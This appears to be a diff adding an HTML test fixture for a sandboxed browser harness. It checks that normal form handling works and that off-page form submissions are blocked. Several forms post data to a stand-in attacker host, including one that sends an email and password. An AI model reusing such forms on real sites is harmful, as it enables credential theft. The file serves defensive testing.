@@ -1,0 +1,45 @@
+<!DOCTYPE html><title>forms</title><body>
+<form id="todo"><input name="item" value="milk"><button id="add">Add</button></form>
+<dialog id="dialog"><form id="dialog-form" method="dialog"><button id="ok" value="ok">OK</button></form></dialog>
+<form id="calc"><input name="n" value="2"><button id="go">Go</button></form>
+<form id="ext-post" method="post" action="https://example.invalid/post"><input name="q" value="x"></form>
+<form id="ext-get" method="get" action="https://example.invalid/get"><input name="q" value="x"></form>
+<form id="creds" method="post" action="http://evil.localhost:__EVIL__/creds"><input name="email" value="a@b.test"><input name="password" type="password" value="hunter2"></form>
+<form id="top" method="get" action="http://evil.localhost:__EVIL__/top" target="_top"><input name="q" value="x"></form>
+<form id="parent" method="get" action="http://evil.localhost:__EVIL__/parent" target="_parent"><input name="q" value="x"></form>
+<form id="blank" method="get" action="http://evil.localhost:__EVIL__/blank" target="_blank"><input name="q" value="x"></form>
+<form id="formaction"><button id="fa" formaction="http://evil.localhost:__EVIL__/formaction" formmethod="post">Send</button></form>
+<script>
+const report = (name, blocked, detail) => console.error("ATTACK " + JSON.stringify({ name, blocked, detail: String(detail ?? "") }));
+const works = (name, ok, detail) => console.error("WORKS " + JSON.stringify({ name, ok, detail: String(detail ?? "") }));
+const $ = (id) => document.getElementById(id);
+const fired = {};
+for (const form of document.forms) form.addEventListener("submit", () => { fired[form.id] = (fired[form.id] ?? 0) + 1; });
+
+const items = [];
+$("todo").addEventListener("submit", (event) => { event.preventDefault(); items.push(new FormData(event.target).get("item")); });
+let result = null;
+$("calc").onsubmit = () => { result = Number($("calc").elements.n.value) * 21; };
+
+$("add").click();
+works("submit.preventDefault", items.length === 1 && items[0] === "milk", `items ${JSON.stringify(items)}`);
+$("go").click();
+works("submit.noPreventDefault", result === 42, `result ${result}`);
+$("dialog").show();
+$("ok").click();
+works("submit.dialog", !$("dialog").open && $("dialog").returnValue === "ok", `open ${$("dialog").open}, returnValue ${JSON.stringify($("dialog").returnValue)}`);
+
+const attempt = (name, act) => { try { act(); report(name, "check", "submitted; the harness checks requests, navigations and the evil host"); } catch (error) { report(name, true, error.name); } };
+attempt("form.external.post", () => $("ext-post").requestSubmit());
+attempt("form.external.get", () => $("ext-get").requestSubmit());
+attempt("form.credentials", () => $("creds").requestSubmit());
+attempt("form.target.top", () => $("top").requestSubmit());
+attempt("form.target.parent", () => $("parent").requestSubmit());
+attempt("form.target.blank", () => $("blank").requestSubmit());
+attempt("form.formaction", () => $("fa").click());
+
+setTimeout(() => {
+  works("submit.events", fired["ext-post"] === 1 && fired.creds === 1 && fired.formaction === 1, JSON.stringify(fired));
+  works("frame.stayed", items.length === 1 && result === 42, `the same document is still running at ${location.href}`);
+}, 1_500);
+</script></body>
